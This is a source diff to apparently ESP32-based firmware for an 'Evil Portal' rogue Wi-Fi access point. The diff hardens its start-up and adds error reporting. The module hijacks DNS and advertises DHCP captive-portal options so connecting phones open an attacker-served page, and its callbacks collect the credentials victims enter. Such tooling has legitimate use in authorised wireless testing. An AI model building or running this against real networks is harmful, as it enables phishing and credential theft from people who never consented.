@@ -17,6 +17,7 @@
 #include <esp_timer.h>
 #include <esp_attr.h>
 #include <furi.h>
+#include <furi_hal_rtc.h>
 #include <btshim.h>
 #include <dolphin/dolphin.h>
 
@@ -25,10 +26,16 @@
 #define DNS_TASK_STACK 4096
 #define EP_MIN_FREE_INTERNAL (56 * 1024)
 #define EP_MIN_LARGEST_INTERNAL (28 * 1024)
+#define EP_AP_IP_STR "192.168.4.1"
+#define EP_AP_IPV4   0xC0A80401U
 
 static volatile bool s_running = false;
 static volatile bool s_paused = false;
+static volatile bool s_ap_started = false;
 static volatile bool s_dns_run = false;
+// Last start-failure stage (static string literal), shown by the UI so a
+// failure without a serial console still says which bring-up step failed.
+static const char* s_last_error = NULL;
 
 // DNS forward cache. iOS bursts 30-60 queries in seconds when CNA closes;
 // the serial-forward path drops most under that load (recvfrom timeouts).
@@ -113,8 +120,10 @@ static void evil_ap_event_handler(void* arg, esp_event_base_t event_base, int32_
             ESP_LOGI(TAG, "AP_STADISCONNECTED %02x:%02x:%02x:%02x:%02x:%02x reason=%u",
                      e->mac[0], e->mac[1], e->mac[2], e->mac[3], e->mac[4], e->mac[5], e->reason);
         } else if(event_id == WIFI_EVENT_AP_START) {
+            s_ap_started = true;
             ESP_LOGI(TAG, "AP_START");
         } else if(event_id == WIFI_EVENT_AP_STOP) {
+            s_ap_started = false;
             ESP_LOGI(TAG, "AP_STOP");
         } else if(event_id == WIFI_EVENT_STA_CONNECTED) {
             if(s_verify_active) {
@@ -233,11 +242,11 @@ static esp_err_t handler_root(httpd_req_t* req) {
 }
 
 // Absolute URL every captive-portal probe is redirected to. Must stay in sync
-// with the AP address set in evil_portal_start_worker() (172.0.0.1/24) and with
+// with the AP address set in evil_portal_start_worker() (192.168.4.1/24) and with
 // the DHCP option-114 captive URL. An absolute URL is required: Android's CNA
 // does not resolve a relative "Location", and an IP literal additionally means
 // the follow-up GET needs no DNS lookup to reach the portal.
-static const char EP_PORTAL_URL[] = "http://172.0.0.1/";
+#define EP_PORTAL_URL "http://" EP_AP_IP_STR "/"
 
 // Captive-portal probe endpoints (Android / Apple / Windows / Firefox / Ubuntu).
 // Answering each of them with a 302 to the portal IS the contract that makes
@@ -512,7 +521,9 @@ static esp_err_t handler_captive_api(httpd_req_t* req) {
     httpd_resp_set_hdr(req, "Cache-Control", "no-store");
     // URL must match EP_PORTAL_URL above.
     httpd_resp_send(
-        req, "{\"captive\":true,\"user-portal-url\":\"http://172.0.0.1/\"}", HTTPD_RESP_USE_STRLEN);
+        req,
+        "{\"captive\":true,\"user-portal-url\":\"" EP_PORTAL_URL "\"}",
+        HTTPD_RESP_USE_STRLEN);
     return ESP_OK;
 }
 
@@ -769,7 +780,7 @@ static void dns_task(void* arg) {
         if(s_ap_netif && esp_netif_get_ip_info(s_ap_netif, &info) == ESP_OK) {
             ap_ip = info.ip.addr;
         } else {
-            ap_ip = htonl(0xAC000001); // 172.0.0.1
+            ap_ip = htonl(EP_AP_IPV4);
         }
         ESP_LOGI(TAG, "DNS bound, redirecting to %u.%u.%u.%u",
                  (unsigned)(ap_ip & 0xff), (unsigned)((ap_ip >> 8) & 0xff),
@@ -822,7 +833,7 @@ static void dns_task(void* arg) {
         //
         // CRITICAL: must connect() the UDP socket BEFORE send() so lwIP picks
         // the source IP from the STA interface's route to upstream, not from
-        // the AP interface (172.0.0.1). The upstream router will drop queries
+        // the AP interface (192.168.4.1). The upstream router will drop queries
         // sourced from a non-LAN IP, causing recvfrom to timeout silently.
         // Falls back to 1.1.1.1 (Cloudflare) if upstream DNS doesn't respond
         // -- some routers block direct DNS queries from non-LAN sources or
@@ -853,7 +864,7 @@ static void dns_task(void* arg) {
             int got_len = 0;
             // Bind forward socket to STA interface IP so lwIP picks the right
             // source. Without this, in APSTA mode lwIP defaults to the AP-side
-            // IP (172.0.0.1) as source, the upstream router sees a packet from
+            // IP (192.168.4.1) as source, the upstream router sees a packet from
             // outside its subnet and drops it -> recvfrom timeouts.
             uint32_t sta_ip_be = 0;
             esp_netif_t* sta_netif = esp_netif_get_handle_from_ifkey("WIFI_STA_DEF");
@@ -940,7 +951,7 @@ static void dns_task(void* arg) {
             buf[qend + 8]  = 0x00;
             buf[qend + 9]  = 0x01;        // TTL 1s - so when bridge becomes active and
                                           // we switch to forward mode, any stale hijack
-                                          // answers (172.0.0.1) the client cached during
+                                          // answers (192.168.4.1) the client cached during
                                           // captive portal expire almost immediately and
                                           // re-resolve to the real IP via forward.
             buf[qend + 10] = 0x00;
@@ -1153,6 +1164,22 @@ bool wlan_hal_evil_portal_karma_get_current(char* out, size_t out_size) {
     return true;
 }
 
+// Tear down this session's AP netif and portal event handlers. Called both on
+// normal stop and on a failed start so no stale netif/handlers survive into a
+// later session whose default event loop may be a different one.
+static void evil_portal_release_ap(void) {
+    if(s_event_handlers_registered) {
+        esp_event_handler_unregister(WIFI_EVENT, ESP_EVENT_ANY_ID, &evil_ap_event_handler);
+        esp_event_handler_unregister(IP_EVENT, IP_EVENT_AP_STAIPASSIGNED, &evil_ap_event_handler);
+        s_event_handlers_registered = false;
+    }
+    if(s_ap_netif) {
+        esp_netif_destroy_default_wifi(s_ap_netif);
+        s_ap_netif = NULL;
+    }
+    s_ap_started = false;
+}
+
 typedef struct {
     const WlanHalEvilPortalConfig* cfg;
     bool result;
@@ -1162,37 +1189,64 @@ static void evil_portal_start_worker(void* arg) {
     EpStartArgs* sa = arg;
     const WlanHalEvilPortalConfig* cfg = sa->cfg;
     sa->result = false;
+    bool wifi_inited = false;
+    bool wifi_started = false;
+    const char* fail_stage = "unknown";
+    esp_err_t err = ESP_OK;
+    s_last_error = NULL;
 
     ESP_LOGI(TAG, "[worker] start: ssid='%s' ch=%u html_len=%u",
              cfg->ssid, cfg->channel, (unsigned)cfg->html_len);
 
-    static bool s_netif_done = false;
-    if(!s_netif_done) {
-        ESP_LOGI(TAG, "[worker] esp_netif_init + event loop");
-        esp_netif_init();
-        esp_err_t evl = esp_event_loop_create_default();
-        if(evl != ESP_OK && evl != ESP_ERR_INVALID_STATE) {
-            ESP_LOGW(TAG, "  event_loop_create: %s", esp_err_to_name(evl));
-        }
-        s_netif_done = true;
+    // The default event loop can be deleted between sessions (wlan_hal_stop()
+    // deletes it when it owns it), so never cache "netif done" across starts:
+    // re-create/validate lwIP and the loop on every bring-up.
+    err = esp_netif_init();
+    if(err != ESP_OK && err != ESP_ERR_INVALID_STATE) {
+        ESP_LOGE(TAG, "  esp_netif_init: %s", esp_err_to_name(err));
+        s_last_error = "netif init";
+        return;
+    }
+    err = esp_event_loop_create_default();
+    if(err != ESP_OK && err != ESP_ERR_INVALID_STATE) {
+        ESP_LOGE(TAG, "  event_loop_create_default: %s", esp_err_to_name(err));
+        s_last_error = "event loop";
+        return;
     }
 
-    if(!s_ap_netif) {
-        ESP_LOGI(TAG, "[worker] creating default AP netif");
-        s_ap_netif = esp_netif_create_default_wifi_ap();
-        if(!s_ap_netif) {
-            ESP_LOGE(TAG, "  AP netif alloc FAILED");
-            return;
-        }
-        // Set AP gateway/netmask to 172.0.0.1/24 (matches Bruce default)
-        esp_netif_dhcps_stop(s_ap_netif);
-        esp_netif_ip_info_t ip_info = {0};
-        IP4_ADDR(&ip_info.ip, 172, 0, 0, 1);
-        IP4_ADDR(&ip_info.gw, 172, 0, 0, 1);
-        IP4_ADDR(&ip_info.netmask, 255, 255, 255, 0);
-        esp_err_t ip_err = esp_netif_set_ip_info(s_ap_netif, &ip_info);
-        ESP_LOGI(TAG, "[worker] AP IP set to 172.0.0.1/24: %s", esp_err_to_name(ip_err));
+    // One fresh AP netif per session. Never reuse a netif left over from an
+    // earlier run: if the default event loop was torn down in between, its
+    // DHCPS status says INIT and esp_netif_dhcps_start() silently does nothing.
+    if(s_ap_netif) {
+        evil_portal_release_ap();
     }
+    ESP_LOGI(TAG, "[worker] creating default AP netif");
+    s_ap_netif = esp_netif_create_default_wifi_ap();
+    if(!s_ap_netif) {
+        ESP_LOGE(TAG, "  AP netif alloc FAILED");
+        s_last_error = "netif alloc";
+        return;
+    }
+
+    fail_stage = "dhcps prestop";
+    err = esp_netif_dhcps_stop(s_ap_netif);
+    if(err != ESP_OK && err != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STOPPED) {
+        ESP_LOGE(TAG, "  dhcps pre-stop: %s", esp_err_to_name(err));
+        goto fail;
+    }
+    // RFC 1918 private subnet (matches ESP-IDF SoftAP default and Hotspot
+    // Arcade). Public 172.0.0.0/8 leases are mishandled by some phones.
+    esp_netif_ip_info_t ip_info = {0};
+    IP4_ADDR(&ip_info.ip, 192, 168, 4, 1);
+    IP4_ADDR(&ip_info.gw, 192, 168, 4, 1);
+    IP4_ADDR(&ip_info.netmask, 255, 255, 255, 0);
+    err = esp_netif_set_ip_info(s_ap_netif, &ip_info);
+    if(err != ESP_OK) {
+        ESP_LOGE(TAG, "  set_ip_info: %s", esp_err_to_name(err));
+        fail_stage = "set ip";
+        goto fail;
+    }
+    ESP_LOGI(TAG, "[worker] AP IP set to " EP_AP_IP_STR "/24: ok");
 
     ESP_LOGI(TAG, "[worker] esp_wifi_init");
     wifi_init_config_t wcfg = WIFI_INIT_CONFIG_DEFAULT();
@@ -1203,16 +1257,25 @@ static void evil_portal_start_worker(void* arg) {
     wcfg.static_rx_buf_num = 2;
     wcfg.dynamic_rx_buf_num = 4;
     wcfg.dynamic_tx_buf_num = 8;
-    esp_err_t err = esp_wifi_init(&wcfg);
+    // ESP-IDF recommends >=6 static RX buffers unless AMPDU is off; disabling
+    // AMPDU/NVS makes the 2/4/8 trim safe for association + DHCP and saves RAM.
+    wcfg.ampdu_rx_enable = 0;
+    wcfg.ampdu_tx_enable = 0;
+    wcfg.nvs_enable = 0;
+    err = esp_wifi_init(&wcfg);
     if(err != ESP_OK) {
         ESP_LOGE(TAG, "  wifi_init: %s", esp_err_to_name(err));
-        return;
+        fail_stage = "wifi init";
+        goto fail;
     }
+    wifi_inited = true;
     esp_wifi_set_storage(WIFI_STORAGE_RAM);
 
     wifi_config_t ap_cfg = {0};
-    strncpy((char*)ap_cfg.ap.ssid, cfg->ssid, 32);
-    ap_cfg.ap.ssid_len = strlen(cfg->ssid);
+    size_t ssid_len = strlen(cfg->ssid);
+    if(ssid_len > sizeof(ap_cfg.ap.ssid)) ssid_len = sizeof(ap_cfg.ap.ssid);
+    memcpy(ap_cfg.ap.ssid, cfg->ssid, ssid_len);
+    ap_cfg.ap.ssid_len = (uint8_t)ssid_len;
     ap_cfg.ap.channel = cfg->channel ? cfg->channel : 1;
     ap_cfg.ap.authmode = WIFI_AUTH_OPEN;
     ap_cfg.ap.max_connection = 4;
@@ -1223,85 +1286,141 @@ static void evil_portal_start_worker(void* arg) {
     err = esp_wifi_set_mode(mode);
     if(err != ESP_OK) {
         ESP_LOGE(TAG, "  set_mode: %s", esp_err_to_name(err));
-        esp_wifi_deinit();
-        return;
+        fail_stage = "set mode";
+        goto fail;
     }
 
     ESP_LOGI(TAG, "[worker] esp_wifi_set_config: ssid='%s' ch=%u", cfg->ssid, ap_cfg.ap.channel);
     err = esp_wifi_set_config(WIFI_IF_AP, &ap_cfg);
     if(err != ESP_OK) {
         ESP_LOGE(TAG, "  set_config: %s", esp_err_to_name(err));
-        esp_wifi_deinit();
-        return;
+        fail_stage = "set config";
+        goto fail;
     }
 
     if(!s_event_handlers_registered) {
-        esp_event_handler_register(WIFI_EVENT, ESP_EVENT_ANY_ID, &evil_ap_event_handler, NULL);
-        esp_event_handler_register(IP_EVENT, IP_EVENT_AP_STAIPASSIGNED, &evil_ap_event_handler, NULL);
+        esp_err_t h1 = esp_event_handler_register(
+            WIFI_EVENT, ESP_EVENT_ANY_ID, &evil_ap_event_handler, NULL);
+        esp_err_t h2 = esp_event_handler_register(
+            IP_EVENT, IP_EVENT_AP_STAIPASSIGNED, &evil_ap_event_handler, NULL);
+        if(h1 != ESP_OK || h2 != ESP_OK) {
+            ESP_LOGE(TAG, "  AP/IP event handlers: %s / %s",
+                     esp_err_to_name(h1), esp_err_to_name(h2));
+            fail_stage = "handlers";
+            if(h1 == ESP_OK) {
+                esp_event_handler_unregister(
+                    WIFI_EVENT, ESP_EVENT_ANY_ID, &evil_ap_event_handler);
+            }
+            if(h2 == ESP_OK) {
+                esp_event_handler_unregister(
+                    IP_EVENT, IP_EVENT_AP_STAIPASSIGNED, &evil_ap_event_handler);
+            }
+            goto fail;
+        }
         s_event_handlers_registered = true;
         ESP_LOGI(TAG, "[worker] AP/IP event handlers registered");
     }
 
+    // AP_START must be processed before touching DHCPS: the default Wi-Fi
+    // handler brings the lwIP netif up there, and esp_netif_dhcps_start()
+    // silently leaves DHCPS in INIT (never starts it) if the netif is not up.
+    s_ap_started = false;
     ESP_LOGI(TAG, "[worker] esp_wifi_start");
     err = esp_wifi_start();
     if(err != ESP_OK) {
         ESP_LOGE(TAG, "  wifi_start: %s", esp_err_to_name(err));
-        esp_wifi_deinit();
-        return;
+        fail_stage = "wifi start";
+        goto fail;
     }
+    wifi_started = true;
 
-    vTaskDelay(pdMS_TO_TICKS(200));
-
-    {
-        // Stop DHCPS so we can set captive-portal URI (RFC 8910 / DHCP option 114)
-        // which iOS 14+/Android 11+ use to open the CNA window directly.
-        esp_netif_dhcps_stop(s_ap_netif);
-
-        // DHCP option 6 (DNS server): advertise the AP itself. Without it, the
-        // client may keep using its previous resolver (or the upstream router in
-        // APSTA/bridge mode), so captive-portal probes resolve to the REAL hosts
-        // through NAT, the OS gets a genuine "online" answer, and no sign-in
-        // sheet ever appears. Pointing DNS at the AP is what routes every probe
-        // into our hijacking resolver -> 302 -> portal.
-        esp_netif_dns_info_t dns_self = {0};
-        dns_self.ip.type = ESP_IPADDR_TYPE_V4;
-        esp_netif_ip_info_t ap_info = {0};
-        if(esp_netif_get_ip_info(s_ap_netif, &ap_info) == ESP_OK) {
-            dns_self.ip.u_addr.ip4.addr = ap_info.ip.addr;
-        } else {
-            dns_self.ip.u_addr.ip4.addr = htonl(0xAC000001); // 172.0.0.1
+    bool ap_ready = false;
+    for(int i = 0; i < 100; i++) { // up to 1 s for AP_START + netif up
+        if(s_ap_started && esp_netif_is_netif_up(s_ap_netif)) {
+            ap_ready = true;
+            break;
         }
-        // ESP_NETIF_DOMAIN_NAME_SERVER is a one-byte DHCPS offer flag, not the
-        // DNS address itself. Passing dns_info_t here read its first byte
-        // (address family == 0) and cleared the offer, so clients kept their
-        // previous resolver: probes reached the real internet, the OS saw
-        // "online", and no sign-in sheet appeared. Set the AP resolver with
-        // esp_netif_set_dns_info (as Hotspot Arcade's ap_announce_portal does),
-        // then enable DHCP option 6 with DHCPS_OFFER_DNS.
-        esp_err_t dns_set = esp_netif_set_dns_info(s_ap_netif, ESP_NETIF_DNS_MAIN, &dns_self);
-        uint8_t dhcps_offer = 0x02; // DHCPS_OFFER_DNS
-        esp_err_t dns_opt = esp_netif_dhcps_option(
-            s_ap_netif, ESP_NETIF_OP_SET, ESP_NETIF_DOMAIN_NAME_SERVER, &dhcps_offer,
-            sizeof(dhcps_offer));
-        ESP_LOGI(
-            TAG,
-            "[worker] DHCP option 6 (DNS=AP) set: dns=%s offer=%s",
-            esp_err_to_name(dns_set),
-            esp_err_to_name(dns_opt));
-
-        // DHCP option 114 must be the captive API endpoint, NOT the portal page:
-        // an HTML answer at this URL makes the OS discard the API and only sniff
-        // probes (no persistent "Log In" entry in network settings).
-        static char captive_url[] = "http://172.0.0.1/captive-api";
-        esp_err_t cp = esp_netif_dhcps_option(
-            s_ap_netif, ESP_NETIF_OP_SET, ESP_NETIF_CAPTIVEPORTAL_URI,
-            captive_url, sizeof(captive_url) - 1);
-        ESP_LOGI(TAG, "[worker] DHCP option 114 set: %s url=%s",
-                 esp_err_to_name(cp), captive_url);
-
-        esp_err_t s = esp_netif_dhcps_start(s_ap_netif);
-        ESP_LOGI(TAG, "[worker] DHCPS started: %s", esp_err_to_name(s));
+        vTaskDelay(pdMS_TO_TICKS(10));
     }
+    if(!ap_ready) {
+        ESP_LOGE(TAG, "  AP start timeout (event=%d netif_up=%d)",
+                 (int)s_ap_started, (int)esp_netif_is_netif_up(s_ap_netif));
+        fail_stage = "AP timeout";
+        goto fail;
+    }
+    ESP_LOGI(TAG, "[worker] AP_START processed, netif up");
+
+    // Stop DHCPS so we can set captive-portal URI (RFC 8910 / DHCP option 114)
+    // which iOS 14+/Android 11+ use to open the CNA window directly.
+    err = esp_netif_dhcps_stop(s_ap_netif);
+    if(err != ESP_OK && err != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STOPPED) {
+        ESP_LOGE(TAG, "  dhcps_stop: %s", esp_err_to_name(err));
+        fail_stage = "dhcps stop";
+        goto fail;
+    }
+
+    // DHCP option 6 (DNS server): advertise the AP itself. Without it, the
+    // client may keep using its previous resolver (or the upstream router in
+    // APSTA/bridge mode), so captive-portal probes resolve to the REAL hosts
+    // through NAT, the OS gets a genuine "online" answer, and no sign-in
+    // sheet ever appears. Pointing DNS at the AP is what routes every probe
+    // into our hijacking resolver -> 302 -> portal.
+    esp_netif_ip_info_t ap_info = {0};
+    err = esp_netif_get_ip_info(s_ap_netif, &ap_info);
+    if(err != ESP_OK) {
+        ESP_LOGE(TAG, "  get_ip_info: %s", esp_err_to_name(err));
+        fail_stage = "get ip";
+        goto fail;
+    }
+    esp_netif_dns_info_t dns_self = {0};
+    dns_self.ip.type = ESP_IPADDR_TYPE_V4;
+    dns_self.ip.u_addr.ip4.addr = ap_info.ip.addr;
+    err = esp_netif_set_dns_info(s_ap_netif, ESP_NETIF_DNS_MAIN, &dns_self);
+    if(err != ESP_OK) {
+        ESP_LOGE(TAG, "  set_dns_info: %s", esp_err_to_name(err));
+        fail_stage = "set dns";
+        goto fail;
+    }
+    // ESP_NETIF_DOMAIN_NAME_SERVER is a one-byte DHCPS offer flag, not the
+    // DNS address itself. Passing dns_info_t here read its first byte
+    // (address family == 0) and cleared the offer, so clients kept their
+    // previous resolver: probes reached the real internet, the OS saw
+    // "online", and no sign-in sheet appeared. Set the AP resolver with
+    // esp_netif_set_dns_info (as Hotspot Arcade's ap_announce_portal does),
+    // then enable DHCP option 6 with DHCPS_OFFER_DNS.
+    uint8_t dhcps_offer = 0x02; // DHCPS_OFFER_DNS
+    err = esp_netif_dhcps_option(
+        s_ap_netif, ESP_NETIF_OP_SET, ESP_NETIF_DOMAIN_NAME_SERVER, &dhcps_offer,
+        sizeof(dhcps_offer));
+    if(err != ESP_OK) {
+        ESP_LOGE(TAG, "  DHCP option 6: %s", esp_err_to_name(err));
+        fail_stage = "opt 6";
+        goto fail;
+    }
+    ESP_LOGI(TAG, "[worker] DHCP option 6 (DNS=AP) set: ok");
+
+    // DHCP option 114 must be the captive API endpoint, NOT the portal page:
+    // an HTML answer at this URL makes the OS discard the API and only sniff
+    // probes (no persistent "Log In" entry in network settings). Static storage:
+    // the DHCPS option keeps a pointer to this string while the AP is up.
+    static char captive_url[] = "http://" EP_AP_IP_STR "/captive-api";
+    err = esp_netif_dhcps_option(
+        s_ap_netif, ESP_NETIF_OP_SET, ESP_NETIF_CAPTIVEPORTAL_URI,
+        captive_url, sizeof(captive_url) - 1);
+    if(err != ESP_OK) {
+        ESP_LOGE(TAG, "  DHCP option 114: %s", esp_err_to_name(err));
+        fail_stage = "opt 114";
+        goto fail;
+    }
+    ESP_LOGI(TAG, "[worker] DHCP option 114 set: url=%s", captive_url);
+
+    err = esp_netif_dhcps_start(s_ap_netif);
+    if(err != ESP_OK) {
+        ESP_LOGE(TAG, "  dhcps_start: %s", esp_err_to_name(err));
+        fail_stage = "dhcps start";
+        goto fail;
+    }
+    ESP_LOGI(TAG, "[worker] DHCPS started");
 
     s_channel = ap_cfg.ap.channel;
     s_cred_cb = cfg->cred_cb;
@@ -1352,9 +1471,8 @@ static void evil_portal_start_worker(void* arg) {
 
     ESP_LOGI(TAG, "[worker] starting HTTP server");
     if(!start_http()) {
-        esp_wifi_stop();
-        esp_wifi_deinit();
-        return;
+        fail_stage = "http";
+        goto fail;
     }
 
     ESP_LOGI(TAG, "[worker] starting DNS task");
@@ -1368,10 +1486,8 @@ static void evil_portal_start_worker(void* arg) {
            MALLOC_CAP_INTERNAL | MALLOC_CAP_8BIT) != pdPASS) {
         ESP_LOGE(TAG, "  DNS task create FAILED");
         s_dns_run = false;
-        stop_http();
-        esp_wifi_stop();
-        esp_wifi_deinit();
-        return;
+        fail_stage = "dns task";
+        goto fail;
     }
 
     if(cfg->karma) {
@@ -1392,17 +1508,53 @@ static void evil_portal_start_worker(void* arg) {
 
     ESP_LOGI(TAG, "[worker] Evil Portal ACTIVE: SSID='%s' Ch=%u",
              cfg->ssid, ap_cfg.ap.channel);
+    s_last_error = NULL;
+    return;
+
+fail:
+    s_last_error = fail_stage;
+    ESP_LOGW(TAG, "[worker] start FAILED at %s, cleaning up", fail_stage);
+    if(wifi_started) esp_wifi_stop();
+    if(wifi_inited) esp_wifi_deinit();
+    evil_portal_release_ap();
+    stop_http();
+    if(s_html_buf) {
+        free(s_html_buf);
+        s_html_buf = NULL;
+        s_html_len = 0;
+    }
+    if(s_router_ssid_options) {
+        free(s_router_ssid_options);
+        s_router_ssid_options = NULL;
+    }
+    s_cred_cb = NULL;
+    s_cred_cb_ctx = NULL;
+    s_valid_cb = NULL;
+    s_valid_cb_ctx = NULL;
+    s_busy_cb = NULL;
+    s_busy_cb_ctx = NULL;
+    s_verify_creds_enabled = false;
+    s_creds_already_valid = false;
+    s_running = false;
+    s_paused = false;
 }
 
 bool wlan_hal_evil_portal_start(const WlanHalEvilPortalConfig* cfg) {
     if(!cfg || !cfg->ssid || !cfg->ssid[0]) {
         ESP_LOGE(TAG, "start: invalid config");
+        s_last_error = "bad cfg";
         return false;
     }
     if(s_running) {
         ESP_LOGW(TAG, "start: already running");
+        s_last_error = "already run";
         return false;
     }
+
+    // Boot Wi-Fi time sync runs in its own task with its own default event
+    // loop/netif. Cancel and wait for it before touching Wi-Fi/lwIP here, as
+    // the other Wi-Fi users do; otherwise both can race the default loop.
+    furi_hal_rtc_boot_sync_abort();
 
     if(wlan_hal_is_started()) {
         ESP_LOGI(TAG, "start: stopping STA mode first");
@@ -1433,6 +1585,7 @@ bool wlan_hal_evil_portal_start(const WlanHalEvilPortalConfig* cfg) {
             "start refused: %u B free, %u B largest",
             (unsigned)free_internal,
             (unsigned)largest_internal);
+        s_last_error = "low heap";
         if(s_bt_was_on) {
             Bt* bt2 = furi_record_open(RECORD_BT);
             bt_start_stack(bt2);
@@ -1445,6 +1598,7 @@ bool wlan_hal_evil_portal_start(const WlanHalEvilPortalConfig* cfg) {
     EpStartArgs sa = {.cfg = cfg, .result = false};
     if(!wlan_hal_run_in_worker(evil_portal_start_worker, &sa)) {
         ESP_LOGE(TAG, "start: worker dispatch failed");
+        s_last_error = "dispatch";
         if(s_bt_was_on) {
             Bt* bt2 = furi_record_open(RECORD_BT);
             bt_start_stack(bt2);
@@ -1481,8 +1635,19 @@ static void evil_portal_stop_worker(void* arg) {
     stop_http();
 
     ESP_LOGI(TAG, "[worker]   esp_wifi_stop + deinit");
-    esp_wifi_stop();
-    esp_wifi_deinit();
+    esp_err_t stop_err = esp_wifi_stop();
+    esp_err_t deinit_err = esp_wifi_deinit();
+    ESP_LOGI(
+        TAG,
+        "[worker]   wifi stop=%s deinit=%s",
+        esp_err_to_name(stop_err),
+        esp_err_to_name(deinit_err));
+
+    // Destroy the per-session AP netif and unregister our event handlers so a
+    // later portal start creates a fresh netif on the (possibly re-created)
+    // default event loop instead of reusing dead state.
+    ESP_LOGI(TAG, "[worker]   releasing AP netif + event handlers");
+    evil_portal_release_ap();
 
     if(s_html_buf) {
         free(s_html_buf);
@@ -1522,6 +1687,10 @@ void wlan_hal_evil_portal_stop(void) {
 
 bool wlan_hal_evil_portal_is_running(void) {
     return s_running;
+}
+
+const char* wlan_hal_evil_portal_last_error(void) {
+    return s_last_error;
 }
 
 uint32_t wlan_hal_evil_portal_get_cred_count(void) {
